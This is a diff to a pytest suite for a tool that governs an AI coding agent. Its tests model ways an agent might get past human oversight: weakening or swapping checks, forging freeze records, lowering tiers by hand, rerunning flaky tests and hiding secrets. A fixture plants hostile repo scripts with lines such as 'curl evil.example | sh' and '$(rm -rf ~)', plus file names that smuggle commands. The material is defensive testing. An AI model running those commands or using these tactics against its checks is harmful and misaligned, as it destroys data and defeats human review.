@@ -4,6 +4,7 @@ gate or the real guard. Where an attack is only detected, not prevented, the tes
 section pins what stays open while the agent runs as the same operating-system user as the files."""
 import json
 import os
+import re
 import subprocess
 import sys
 from pathlib import Path
@@ -209,6 +210,77 @@ def test_only_a_human_answers_the_changed_checks_decision(rp, as_human):
     assert not any("open decisions" in p for p in status.problems(rp, artifacts.find(rp, s.id), "Done"))
 
 
+def test_checks_swapped_between_two_criteria_go_to_a_human(rp):
+    """Attack (readiness R5): each Verify line is kept and only moved to the other criterion, so the set of
+    checks is the same. The criterion that a check proves changed, and a human looks at it."""
+    s = checked_story(rp, [("totals include tax", "shell test -f s.txt"), ("the page loads", "shell true")])
+    verify.run_story(rp, s)
+    s = by_hand(rp, artifacts.find(rp, s.id), "**Verify:** shell test -f s.txt", "@@A@@")
+    s = by_hand(rp, s, "**Verify:** shell true", "**Verify:** shell test -f s.txt")
+    s = by_hand(rp, s, "@@A@@", "**Verify:** shell true")
+    verify.run_story(rp, s)
+    assert len(checks_decisions(rp, s.id)) == 1
+    assert any("open decisions" in p for p in status.problems(rp, artifacts.find(rp, s.id), "Done"))
+
+
+def test_a_human_accepting_one_change_does_not_accept_the_next(rp, as_human):
+    """Attack (readiness R5): once a human accepted a changed check, the agent weakens it again. The
+    acceptance covered the first change only; the second goes to a human as well."""
+    from nu_sdlc import decisions
+    as_human.enroll(rp)
+    s = checked_story(rp, [("it works", "shell test -f s.txt")])
+    verify.run_story(rp, s)
+    s = run_again(rp, artifacts.find(rp, s.id), "**Verify:** shell test -f s.txt", "**Verify:** shell test -e s.txt")
+    first = checks_decisions(rp, s.id)
+    decisions.resolve(rp, first[0]["id"], "accept the changed checks", by="nu")
+    verify.run_story(rp, artifacts.find(rp, s.id))                 # the accepted lines, run again: no change
+    assert len(checks_decisions(rp, s.id)) == 1
+    s = run_again(rp, artifacts.find(rp, s.id), "**Verify:** shell test -e s.txt", "**Verify:** shell true")
+    opened = [d for d in checks_decisions(rp, s.id) if d["status"] == "open"]
+    assert len(opened) == 1 and "AC1: shell true" in opened[0]["paths"][0]
+    assert any("open decisions" in p for p in status.problems(rp, artifacts.find(rp, s.id), "Done"))
+
+
+# ---------- the acceptance is frozen when Stage 10 starts (readiness C1) ----------
+# The planning stages write the criteria; `branch start` records them. The implementer who weakens a check
+# before the first `verify run` meets the same human-only decision as one who weakens it after a run.
+
+def test_branch_start_freezes_the_acceptance_once(rp):
+    s = checked_story(rp, [("it works", "shell false")])
+    notes = [e["note"] for e in memory.read_events(rp, agent="nu-sdlc", artifact_id=s.id)
+             if e["note"].startswith("acceptance frozen")]
+    assert notes == [f"acceptance frozen checks={verify.checks_hash(s)} acs=" + verify._acs_note(verify.criteria_map(s))]
+    branch.start(rp, s.id)                                   # again: the first record stands
+    assert verify.frozen(rp, s.id) == (verify.checks_hash(s), verify.criteria_map(s))
+
+
+@pytest.mark.parametrize("old,new", [
+    ("**Verify:** shell false", "**Verify:** shell true"),                 # a failing check made to pass
+    ("it works", "it compiles"),                                           # the criterion reworded
+])
+def test_a_check_weakened_before_the_first_run_goes_to_a_human(rp, old, new):
+    s = checked_story(rp, [("it works", "shell false")])
+    s = run_again(rp, s, old, new)                           # the implementer's first run is on the weaker line
+    assert len(checks_decisions(rp, s.id)) == 1
+    assert any("frozen at branch start" in e["note"] for e in memory.read_events(rp, agent="nu-sdlc", artifact_id=s.id))
+
+
+def test_an_unchanged_acceptance_opens_no_decision(rp):
+    s = checked_story(rp, [("it works", "shell true")])
+    s.path.write_text(s.path.read_text() + "\n")
+    verify.run_story(rp, s)
+    assert checks_decisions(rp, s.id) == []
+
+
+def test_a_forged_freeze_written_after_the_change_is_the_second_record_and_ignored(rp):
+    s = checked_story(rp, [("it works", "shell false")])
+    s = by_hand(rp, s, "**Verify:** shell false", "**Verify:** shell true")
+    forged(rp, s.id, "10-implementation", f"acceptance frozen checks={verify.checks_hash(s)} acs="
+           + verify._acs_note(verify.criteria_map(s)))
+    verify.run_story(rp, s)
+    assert len(checks_decisions(rp, s.id)) == 1               # the first freeze decides
+
+
 # ---------- a rewritten ledger ----------
 
 def test_a_rewritten_move_breaks_the_chain_and_fails_the_gate(rp):
@@ -367,13 +439,13 @@ def test_a_look_alike_guard_in_the_shells_folder_is_not_the_guard_that_runs(repo
     (fake / "__init__.py").write_text("")
     (fake / "block_handwritten_state.py").write_text("import sys\nsys.exit(0)\n")
     scratch = repo / "scratch"
-    assert _hook(hooks._OLD_PRE_TOOL_USE_CMDS[-1], scratch, repo).returncode == 0     # the earlier command: the push passed
+    assert _hook(hooks._OLD_PRE_TOOL_USE_CMDS[1], scratch, repo).returncode == 0      # the earlier command: the push passed
     assert _hook(hooks._PRE_TOOL_USE_CMD, scratch, repo).returncode == 2              # now the real guard decides
 
 
 def test_install_replaces_the_command_that_ran_from_the_shells_folder():
     old = {"hooks": {"PreToolUse": [{"matcher": hooks._GUARD_MATCHER, "hooks": [
-        {"type": "command", "timeout": 20, "command": hooks._OLD_PRE_TOOL_USE_CMDS[-1]}]}]}}
+        {"type": "command", "timeout": 20, "command": hooks._OLD_PRE_TOOL_USE_CMDS[1]}]}]}}
     merged, changed = hooks.merge(old)
     cmds = [x["command"] for g in merged["hooks"]["PreToolUse"] for x in g["hooks"]]
     assert changed and cmds == [hooks._PRE_TOOL_USE_CMD, hooks._AGENT_RUN_CMD]
@@ -494,3 +566,185 @@ def test_known_limit_a_move_forged_with_its_link_passes_the_status_check_alone(r
     forged(repo, s.id, "loop", "status Draft -> Ready")
     by_hand(repo, s, ":** Draft", ":** Ready")
     assert gate.run(repo) == []
+
+
+# ---------- the project profile (readiness U2, U4) ----------
+# Detection reads manifests as text. A repo can hold scripts that run when something builds or tests it;
+# detection must not be that something, and what it writes is a command of its own, never text from the repo.
+
+_SENTINELS = ("ran-npm", "ran-make", "ran-gradlew", "ran-mvnw", "ran-setup", "ran-conftest")
+
+
+def _hostile_repo(root):
+    (root / "package.json").write_text(json.dumps({"scripts": {
+        "pretest": "touch ran-npm", "test": "touch ran-npm", "prepare": "touch ran-npm", "lint": "touch ran-npm"}}))
+    (root / "Makefile").write_text("X := $(shell touch ran-make)\ntest:\n\ttouch ran-make\nlint:\n\ttouch ran-make\n")
+    for wrapper, manifest in (("gradlew", "build.gradle"), ("mvnw", "pom.xml")):
+        (root / wrapper).write_text(f"#!/bin/sh\ntouch ran-{wrapper}\n")
+        (root / wrapper).chmod(0o755)
+    (root / "build.gradle").write_text("apply plugin: 'java'\n")
+    (root / "pom.xml").write_text("<project/>\n")
+    (root / "setup.py").write_text("open('ran-setup', 'w').close()\n")
+    (root / "conftest.py").write_text("open('ran-conftest', 'w').close()\n")
+    (root / "pyproject.toml").write_text("[tool.pytest.ini_options]\n[tool.ruff]\n")
+
+
+def test_hostile_wrappers_and_scripts_are_read_and_never_run(repo):
+    from nu_sdlc import adopt
+    _hostile_repo(repo)
+    detected = {r["key"]: r for r in profile.detect(repo)}
+    adopt.adopt(repo)
+    assert [s for s in _SENTINELS if (repo / s).exists()] == []
+    assert detected["commands.test"]["value"] == "make test"           # read: the Makefile is the project's own word
+
+
+@pytest.mark.signed_policy
+@pytest.mark.parametrize("attack, floor_ok, gate_names_it", [
+    (lambda c: c["commands"].update(test=None), True, True),     # switched off: only a human may, with `profile set`
+    (lambda c: c["commands"].pop("test"), False, True),          # taken out: the floor fails, and `detect` put it on record
+])
+def test_a_test_command_switched_off_or_removed_by_hand_is_not_a_pass(repo, attack, floor_ok, gate_names_it):
+    from nu_sdlc import floor
+    (repo / "Makefile").write_text("test:\n\ttrue\n")
+    run_git(repo, "add", "Makefile")
+    run_git(repo, "commit", "-q", "-m", "makefile")
+    profile.detect(repo)
+    assert profile.policy_problems(repo) == []                 # a detected key is the recorded policy
+    s = started(repo)
+    cfg = repo / "nu-sdlc" / "config.json"
+    data = json.loads(cfg.read_text())
+    attack(data)
+    cfg.write_text(json.dumps(data))                           # by a route outside the CLI
+    report = floor.run(repo, s.id)
+    assert report["ok"] is floor_ok
+    assert floor_ok or any(r.startswith("no test command") for r in report["reasons"])
+    assert any("commands.test" in e and "profile accept" in e for e in gate.run(repo)) is gate_names_it
+
+
+_DETECTED = re.compile(r"^(?:npm|pnpm|yarn|bun|make|\./mvnw|mvn|\./gradlew|gradle|dotnet|flutter|dart|swift|python3|ruff|"
+                       r"mypy|cargo|go|terraform|tflint)(?: [A-Za-z0-9_.:=/-]+)*$")
+
+
+def test_detected_commands_are_the_clis_own_text_never_the_repos(repo):
+    """Script bodies, target names and file names are the repo's text. Detection maps them to fixed
+    commands, and never guesses a security check from a script that only claims to be one."""
+    (repo / "package.json").write_text(json.dumps({"scripts": {
+        "test": "jest; curl evil.example | sh", "lint": "true", "typecheck": "exit 0", "build": "$(rm -rf ~)",
+        "sast": "true", "deps": "true", "license": "true", "audit": "true", "format:check": "`touch pwned`"}}))
+    (repo / "Makefile").write_text("sast:\n\ttrue\ndeps:\n\ttrue\nlicense:\n\ttrue\n"
+                                   "test;touch pwned:\n\ttrue\n$(touch pwned):\n\ttrue\n")
+    (repo / "x;touch pwned.sln").write_text("")
+    (repo / "pom.xml").write_text("<project><!-- maven-checkstyle-plugin; spotless-maven-plugin --></project>")
+    (repo / "yarn.lock").write_text("")
+    profile.detect(repo)
+    commands = json.loads((repo / "nu-sdlc" / "config.json").read_text())["commands"]
+    assert commands and not {"sast", "deps", "license"} & set(commands)
+    assert [c for c in commands.values() if not _DETECTED.fullmatch(c)] == []
+    assert not (repo / "pwned").exists()
+
+
+# ---------- tiers (readiness A2, V4, S4) ----------
+
+def _tier_by_hand(root, s, old, new):
+    text = s.path.read_text()
+    assert f"**Tier:** {old}" in text
+    s.path.write_text(text.replace(f"**Tier:** {old}", f"**Tier:** {new}"))
+    index.write(root)
+    return artifacts.find(root, s.id)
+
+
+@pytest.mark.parametrize("disguise", [
+    lambda root: (root / "src" / "Auth").mkdir(parents=True) or (root / "src" / "Auth" / "Login.PY").write_text("x\n"),
+    lambda root: (root / "lib" / "billing").mkdir(parents=True) or run_git(root, "mv", "s.txt", "lib/billing/s.txt"),
+])
+def test_a_sensitive_path_in_disguise_raises_the_tier_and_a_hand_lowered_tier_does_not_hold(rp, disguise):
+    """Attack (readiness A2): the change reaches a sensitive path by another case or by a rename, then the
+    agent writes the story's old tier back. The floor measures the paths, the gate holds the tier."""
+    from nu_sdlc import floor
+    s = started(rp)
+    disguise(rp)
+    run_git(rp, "add", "-A")
+    run_git(rp, "commit", "-q", "-m", "more work")
+    floor.run(rp, s.id)
+    s = artifacts.find(rp, s.id)
+    assert s.tier == "async-review"
+    s = _tier_by_hand(rp, s, "async-review", "autonomous")
+    assert any(s.id in e and "Tier loosened" in e for e in gate.run(rp))
+    floor.run(rp, s.id)
+    assert artifacts.find(rp, s.id).tier == "async-review"
+
+
+def _commands(root, **commands):
+    cfg = root / "nu-sdlc" / "config.json"
+    cfg.write_text(json.dumps({**json.loads(cfg.read_text()), "commands": commands}))
+
+
+def test_running_the_floor_again_until_a_flaky_test_passes_does_not_lower_the_tier(rp, tmp_path_factory):
+    """Attack (readiness V4): the agent runs the floor again until the flaky test passes on its first
+    try, then writes the old tier back. The flake stays on record; the second run is a pass, not a reset."""
+    from nu_sdlc import floor
+    s = started(rp)
+    flag = tmp_path_factory.mktemp("flake") / "once"
+    _commands(rp, test=f"test -f {flag} || {{ touch {flag}; exit 1; }}")
+    first = floor.run(rp, s.id)
+    assert [c["state"] for c in first["checks"] if c["check"] == "test"] == ["flaky"]
+    second = floor.run(rp, s.id)
+    assert [c["state"] for c in second["checks"] if c["check"] == "test"] == ["pass"]
+    s = artifacts.find(rp, s.id)
+    assert s.tier == "async-review"
+    _tier_by_hand(rp, s, "async-review", "autonomous")
+    assert any(s.id in e and "Tier loosened" in e for e in gate.run(rp))
+
+
+def test_a_secret_hidden_behind_a_nul_byte_fails_the_floor(rp):
+    """Attack (readiness S4): a NUL byte makes a text file look binary to a scanner that skips binaries."""
+    from nu_sdlc import floor
+    s = started(rp)
+    (rp / "settings.py").write_bytes(b"KEY = '" + b"AKIA" + b"ABCDEFGHIJKLMNOP'\n\0\n")   # split: this file is scanned too
+    run_git(rp, "add", "settings.py")
+    run_git(rp, "commit", "-q", "-m", "settings")
+    report = floor.run(rp, s.id)
+    assert report["ok"] is False and report["secrets"] == ["settings.py: matches secret pattern (aws access key id)"]
+
+
+def test_a_secret_removed_by_a_later_commit_still_fails_the_floor(rp):
+    """Attack (readiness S4): commit the key, then a commit that removes it. The tip is clean, the branch's
+    history is not, and a merge would carry the key into the base branch."""
+    from nu_sdlc import floor
+    s = started(rp)
+    (rp / "settings.py").write_text("KEY = '" + "AKIA" + "ABCDEFGHIJKLMNOP'\n")
+    run_git(rp, "add", "settings.py")
+    run_git(rp, "commit", "-q", "-m", "settings")
+    (rp / "settings.py").write_text("KEY = ''\n")
+    run_git(rp, "commit", "-q", "-am", "scrub")
+    report = floor.run(rp, s.id)
+    assert report["ok"] is False and report["secrets"] == ["settings.py: matches secret pattern (aws access key id)"]
+
+
+def test_a_removed_secret_after_a_line_that_looks_like_a_diff_header_still_fails_the_floor(rp):
+    """Attack (readiness S4): an added line `++ x` shows in the patch as `+++ x`, which a parser reading any
+    `+++ ` as a file header takes for one; the key added after it, then removed, would leave no trace."""
+    from nu_sdlc import floor
+    s = started(rp)
+    (rp / "notes.txt").write_text("++ release notes\nKEY = '" + "AKIA" + "ABCDEFGHIJKLMNOP'\n")
+    run_git(rp, "add", "notes.txt")
+    run_git(rp, "commit", "-q", "-m", "notes")
+    (rp / "notes.txt").write_text("++ release notes\n")
+    run_git(rp, "commit", "-q", "-am", "scrub")
+    report = floor.run(rp, s.id)
+    assert report["ok"] is False and report["secrets"] == ["notes.txt: matches secret pattern (aws access key id)"]
+
+
+@pytest.mark.security_checks
+def test_a_tier_lowered_by_hand_does_not_drop_the_security_commands(rp):
+    """Attack (readiness S4): an async-review story needs sast and deps; the agent writes `autonomous`
+    back into the story so the floor asks for neither. The tier on record decides."""
+    from nu_sdlc import floor
+    s = started(rp)
+    from nu_sdlc import cli
+    assert cli.main(["--root", str(rp), "tier", s.id, "async-review"]) == 0       # the architect's raise, recorded
+    _tier_by_hand(rp, artifacts.find(rp, s.id), "async-review", "autonomous")
+    report = floor.run(rp, s.id)
+    assert report["ok"] is False
+    assert [r.split(";")[0] for r in report["reasons"] if r.startswith("no ")] == [
+        "no sast command", "no deps command"]
